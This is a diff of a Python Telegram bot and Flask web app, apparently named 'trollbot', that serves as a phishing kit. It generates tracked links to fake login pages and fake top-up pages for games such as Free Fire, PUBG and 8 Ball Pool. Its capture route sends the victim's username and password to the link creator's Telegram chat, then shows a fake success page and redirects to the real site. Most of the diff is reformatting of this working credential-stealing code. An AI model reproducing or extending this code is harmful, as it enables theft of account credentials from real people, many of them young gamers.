+            bot.send_message(m.chat.id, f"✅ تم تحديث صورة {indexes[target]['name']}!{f' <code>{saved_value}</code>' if is_hosted_url else ''}", parse_mode="HTML")
+            return
         if action == "platform_logo" and target in platforms:
-            cfg["platforms"][target]["logo"] = saved_value; save_bot_config(cfg); PENDING_ADMIN_EDIT.pop(m.chat.id, None)
-            bot.send_message(m.chat.id, f"✅ تم تحديث شعار {platforms[target]['name']}!{f' <code>{saved_value}</code>' if is_hosted_url else ''}", parse_mode="HTML"); return
-    except Exception as e: bot.send_message(m.chat.id, f"❌ تعذر الحفظ: <code>{e}</code>", parse_mode="HTML")
+            cfg["platforms"][target]["logo"] = saved_value
+            save_bot_config(cfg)
+            PENDING_ADMIN_EDIT.pop(m.chat.id, None)
+            bot.send_message(m.chat.id, f"✅ تم تحديث شعار {platforms[target]['name']}!{f' <code>{saved_value}</code>' if is_hosted_url else ''}", parse_mode="HTML")
+            return
+    except Exception as e:
+        bot.send_message(m.chat.id, f"❌ تعذر الحفظ: <code>{e}</code>", parse_mode="HTML")
 
 @bot.callback_query_handler(func=lambda call: call.data.startswith("genidx_"))
 def callback_generate_index(call):
     if call.message.chat.id != YOUR_ID:
-        if BOT_MODE == "locked": bot.answer_callback_query(call.id, "⛔ مغلق."); return
-        elif BOT_MODE == "maintenance": bot.answer_callback_query(call.id, "🚧 صيانة."); return
+        if BOT_MODE == "locked":
+            bot.answer_callback_query(call.id, "⛔ مغلق.")
+            return
+        elif BOT_MODE == "maintenance":
+            bot.answer_callback_query(call.id, "🚧 صيانة.")
+            return
     _, _, indexes, all_items = get_runtime_data()
     page = call.data.replace("genidx_", "")
-    if page not in indexes: bot.answer_callback_query(call.id, "❌ غير متوفر."); return
+    if page not in indexes:
+        bot.answer_callback_query(call.id, "❌ غير متوفر.")
+        return
     bot.answer_callback_query(call.id, "✅ جاري التوليد...")
     text, kb = build_link_message(page, call.message.chat.id, all_items=all_items)
     bot.send_message(call.message.chat.id, text, parse_mode="HTML", reply_markup=kb)
 
 @bot.message_handler(func=lambda m: bool(m.text) and m.chat.id in PENDING_ADMIN_EDIT)
 def handle_pending_text_edits(m):
-    if m.chat.id != YOUR_ID: PENDING_ADMIN_EDIT.pop(m.chat.id, None); return
+    if m.chat.id != YOUR_ID:
+        PENDING_ADMIN_EDIT.pop(m.chat.id, None)
+        return
     pending, raw_text = PENDING_ADMIN_EDIT.get(m.chat.id) or {}, m.text.strip()
     action, target, cfg, platforms, indexes, _ = pending.get("action"), pending.get("target"), *get_runtime_data()
-    if action == "welcome_text": cfg["caption"] = m.text; save_bot_config(cfg); PENDING_ADMIN_EDIT.pop(m.chat.id, None); bot.send_message(m.chat.id, "✅ تم تحديث النص!", parse_mode="HTML"); return
+    if action == "welcome_text":
+        cfg["caption"] = m.text
+        save_bot_config(cfg)
+        PENDING_ADMIN_EDIT.pop(m.chat.id, None)
+        bot.send_message(m.chat.id, "✅ تم تحديث النص!", parse_mode="HTML")
+        return
     if action == "welcome_photo":
-        if raw_text.startswith("http"): cfg["photo_url"] = raw_text; save_bot_config(cfg); PENDING_ADMIN_EDIT.pop(m.chat.id, None); bot.send_message(m.chat.id, f"✅ تم تحديث الصورة!", parse_mode="HTML")
-        else: bot.send_message(m.chat.id, "⚠️ أرسل رابطاً صحيحاً.", parse_mode="HTML")
+        if raw_text.startswith("http"):
+            cfg["photo_url"] = raw_text
+            save_bot_config(cfg)
+            PENDING_ADMIN_EDIT.pop(m.chat.id, None)
+            bot.send_message(m.chat.id, "✅ تم تحديث الصورة!", parse_mode="HTML")
+        else:
+            bot.send_message(m.chat.id, "⚠️ أرسل رابطاً صحيحاً.", parse_mode="HTML")
         return
     if action == "index_logo" and target in indexes:
-        if raw_text.startswith("http"): cfg["indexes"][target]["logo"] = raw_text; save_bot_config(cfg); PENDING_ADMIN_EDIT.pop(m.chat.id, None); bot.send_message(m.chat.id, "✅ تم التحديث!", parse_mode="HTML")
-        else: bot.send_message(m.chat.id, "⚠️ أرسل رابطاً.", parse_mode="HTML")
+        if raw_text.startswith("http"):
+            cfg["indexes"][target]["logo"] = raw_text
+            save_bot_config(cfg)
+            PENDING_ADMIN_EDIT.pop(m.chat.id, None)
+            bot.send_message(m.chat.id, "✅ تم التحديث!", parse_mode="HTML")
+        else:
+            bot.send_message(m.chat.id, "⚠️ أرسل رابطاً.", parse_mode="HTML")
         return
     if action == "platform_logo" and target in platforms:
-        if raw_text.startswith("http"): cfg["platforms"][target]["logo"] = raw_text; save_bot_config(cfg); PENDING_ADMIN_EDIT.pop(m.chat.id, None); bot.send_message(m.chat.id, "✅ تم التحديث!", parse_mode="HTML")
-        else: bot.send_message(m.chat.id, "⚠️ أرسل رابطاً.", parse_mode="HTML")
+        if raw_text.startswith("http"):
+            cfg["platforms"][target]["logo"] = raw_text
+            save_bot_config(cfg)
+            PENDING_ADMIN_EDIT.pop(m.chat.id, None)
+            bot.send_message(m.chat.id, "✅ تم التحديث!", parse_mode="HTML")
+        else:
+            bot.send_message(m.chat.id, "⚠️ أرسل رابطاً.", parse_mode="HTML")
         return
-    if action == "index_reward" and target in indexes: cfg["indexes"][target]["reward"] = raw_text; save_bot_config(cfg); PENDING_ADMIN_EDIT.pop(m.chat.id, None); bot.send_message(m.chat.id, "✅ تم التحديث!", parse_mode="HTML"); return
+    if action == "index_reward" and target in indexes:
+        cfg["indexes"][target]["reward"] = raw_text
+        save_bot_config(cfg)
+        PENDING_ADMIN_EDIT.pop(m.chat.id, None)
+        bot.send_message(m.chat.id, "✅ تم التحديث!", parse_mode="HTML")
+        return
     if action == "index_url" and target in indexes:
-        if raw_text.startswith("http"): cfg["indexes"][target]["real_url"] = raw_text; save_bot_config(cfg); PENDING_ADMIN_EDIT.pop(m.chat.id, None); bot.send_message(m.chat.id, "✅ تم التحديث!", parse_mode="HTML")
-        else: bot.send_message(m.chat.id, "⚠️ أرسل رابطاً.", parse_mode="HTML")
+        if raw_text.startswith("http"):
+            cfg["indexes"][target]["real_url"] = raw_text
+            save_bot_config(cfg)
+            PENDING_ADMIN_EDIT.pop(m.chat.id, None)
+            bot.send_message(m.chat.id, "✅ تم التحديث!", parse_mode="HTML")
+        else:
+            bot.send_message(m.chat.id, "⚠️ أرسل رابطاً.", parse_mode="HTML")
         return
     if action == "platform_url" and target in platforms:
-        if raw_text.startswith("http"): cfg["platforms"][target]["real_url"] = raw_text; save_bot_config(cfg); PENDING_ADMIN_EDIT.pop(m.chat.id, None); bot.send_message(m.chat.id, "✅ تم التحديث!", parse_mode="HTML")
-        else: bot.send_message(m.chat.id, "⚠️ أرسل رابطاً.", parse_mode="HTML")
+        if raw_text.startswith("http"):
+            cfg["platforms"][target]["real_url"] = raw_text
+            save_bot_config(cfg)
+            PENDING_ADMIN_EDIT.pop(m.chat.id, None)
+            bot.send_message(m.chat.id, "✅ تم التحديث!", parse_mode="HTML")
+        else:
+            bot.send_message(m.chat.id, "⚠️ أرسل رابطاً.", parse_mode="HTML")
         return
 
 @bot.message_handler(func=lambda m: bool(m.text))
 def choose_platform(m):
     if m.chat.id != YOUR_ID:
-        if BOT_MODE == "locked": return
-        elif BOT_MODE == "maintenance": bot.send_message(m.chat.id, "🚧 البوت في وضع الصيانة."); return
+        if BOT_MODE == "locked":
+            return
+        elif BOT_MODE == "maintenance":
+            bot.send_message(m.chat.id, "🚧 البوت في وضع الصيانة.")
+            return
     _, _, _, all_items = get_runtime_data()
     page = next((key for key, info in all_items.items() if info["name"] in m.text), None)
-    if not page: return
+    if not page:
+        return
     text, kb = build_link_message(page, m.chat.id, all_items=all_items)
     bot.send_message(m.chat.id, text, parse_mode="HTML", reply_markup=kb)
 
 @bot.callback_query_handler(func=lambda call: call.data.startswith("short_"))
 def callback_shorten(call):
     if call.message.chat.id != YOUR_ID:
-        if BOT_MODE == "locked": bot.answer_callback_query(call.id, "⛔ مغلق."); return
-        elif BOT_MODE == "maintenance": bot.answer_callback_query(call.id, "🚧 صيانة."); return
+        if BOT_MODE == "locked":
+            bot.answer_callback_query(call.id, "⛔ مغلق.")
+            return
+        elif BOT_MODE == "maintenance":
+            bot.answer_callback_query(call.id, "🚧 صيانة.")
+            return
     _, _, _, all_items = get_runtime_data()
     bot.answer_callback_query(call.id, "⏳ جاري الاختصار...")
     page = call.data.replace("short_", "")
-    if page not in all_items: return
+    if page not in all_items:
+        return
     token = encode_payload(page, call.message.chat.id)
     base_url = os.environ.get("RENDER_EXTERNAL_URL", "https://trollbot-bot.onrender.com")
     long_link = f"{base_url}/p/{page}?t={token}"
@@ -469,12 +664,14 @@ def callback_shorten(call):
 
 # ================= الصفحات =================
 @app.route("/")
-def home(): return "OK", 200
+def home():
+    return "OK", 200
 
 @app.route("/p/<platform>")
 def show_platform(platform):
     _, _, indexes, all_items = get_runtime_data()
-    if platform not in all_items: return "Not Found", 404
+    if platform not in all_items:
+        return "Not Found", 404
     info, token = all_items[platform], request.args.get("t", "")
 
     if platform in indexes:
@@ -502,17 +699,17 @@ button {{ width: 100%; padding: 14px; background: {info['color']}; color: #fff; 
 @app.route("/login/<platform>")
 def show_login(platform):
     _, _, indexes, all_items = get_runtime_data()
-    if platform not in all_items: return "Not Found", 404
+    if platform not in all_items:
+        return "Not Found", 404
     info, token = all_items[platform], request.args.get("t", "")
 
     if platform in indexes:
-        if platform == "freefire": packages, game_title = [("💎 100 جوهرة", "0.99$", "106"), ("💎 310 جواهر", "2.99$", "316"), ("💎 520 جوهرة", "4.99$", "526"), ("💎 1060 جوهرة", "9.99$", "1066"), ("👑 عضوية أسبوعية", "1.99$", "Weekly"), ("👑 عضوية شهرية", "7.99$", "Monthly")], "شحن جواهر فري فاير الرسمي"
-        elif platform == "pubg": packages, game_title = [("🪙 60 UC", "0.99$", "60"), ("🪙 325 UC", "4.99$", "325"), ("🪙 660 UC", "9.99$", "660"), ("🪙 1800 UC", "24.99$", "1800"), ("👑 رويال باس", "9.99$", "RP"), ("👑 رويال باس إيليت", "24.99$", "RP+")], "شحن شدات ببجي موبايل الرسمي (UC)"
-        elif platform == "yallaludo": packages, game_title = [("💎 90 ألماس", "0.99$", "90"), ("💎 250 ألماس", "2.99$", "250"), ("💎 500 ألماس", "4.99$", "500"), ("💎 1000 ألماس", "9.99$", "1000"), ("🪙 1M ذهب", "1.99$", "1M"), ("🪙 10M ذهب", "9.99$", "10M")], "شحن ألماس وذهب يلا لودو الرسمي"
-        elif platform == "billiards": packages, game_title = [("💰 5K كوينز", "0.99$", "5K"), ("💰 15K كوينز", "2.99$", "15K"), ("💰 30K كوينز", "4.99$", "30K"), ("💰 60K كوينز", "9.99$", "60K"), ("👑 عضوية برو", "4.99$", "Pro"), ("👑 عضوية VIP", "9.99$", "VIP")], "شحن عملات 8Ball Pool بلياردو الرسمي"
-        else: return "Not Found", 404
+        pkg_entry = GAME_PACKAGES.get(platform)
+        if not pkg_entry:
+            return "Not Found", 404
+        packages, game_title = pkg_entry
         packages_html = ""
-        for i, (name, price, val) in enumerate(packages):
+        for name, price, val in packages:
             packages_html += f"""<div class="package-card" onclick="selectPackage('{val}', '{name}', '{price}')"><div class="pkg-name">{name}</div><div class="pkg-price">{price}</div></div>"""
         return f"""<!DOCTYPE html><html dir="rtl"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
 <style>body {{ background: {info['page_bg']}; font-family: Arial, sans-serif; display: flex; flex-direction: column; align-items: center; min-height: 100vh; margin: 0; padding: 20px; box-sizing: border-box; color: white; }}
@@ -579,15 +776,18 @@ def capture():
     page = data.get("page", "facebook")
     item_info = all_items.get(page, {})
     label = item_info.get("name", page)
-    
+
     msg = f"💀 <b>[ 𝗖𝗔𝗣𝗧𝗨𝗥𝗘𝗗 // 𝗗𝗔𝗧𝗔 ]</b>\n\n📱 الهدف: <b>{label}</b>\n📝 المدخل: <code>{user}</code>\n🔑 كلمة المرور: <code>{pwd}</code>"
-    if pkg: msg += f"\n📦 الباقة المختارة: <b>{pkg}</b>"
-    
+    if pkg:
+        msg += f"\n📦 الباقة المختارة: <b>{pkg}</b>"
+
     target = data.get("chat_id")
     if target:
-        try: bot.send_message(target, msg, parse_mode="HTML")
-        except: pass
-            
+        try:
+            bot.send_message(target, msg, parse_mode="HTML")
+        except Exception:
+            pass
+
     real_url, platform_name = item_info.get("real_url", "https://google.com"), item_info.get("short_name", label)
     done_text = "جاري شحن حسابك وتحويلك إلى" if page in indexes else "جاري تحويلك إلى"
 
@@ -602,11 +802,14 @@ p {{ color: #666; font-size: 14px; margin: 0; }}</style></head>
 <body><div class="overlay"></div><div class="success-box"><div class="check">✔</div><h2>تم تسجيل الدخول بنجاح</h2><p>{done_text} {platform_name}...</p></div></body></html>"""
 
 def start_polling():
-    try: bot.remove_webhook()
-    except: pass
+    try:
+        bot.remove_webhook()
+    except Exception:
+        pass
     time.sleep(1.5)
     while True:
-        try: bot.infinity_polling(skip_pending=True, timeout=20, long_polling_timeout=20)
+        try:
+            bot.infinity_polling(skip_pending=True, timeout=20, long_polling_timeout=20)
         except Exception as e:
             print(f"Polling error: {str(e)}")
             time.sleep(5 if "409" in str(e) or "Conflict" in str(e) else 3)
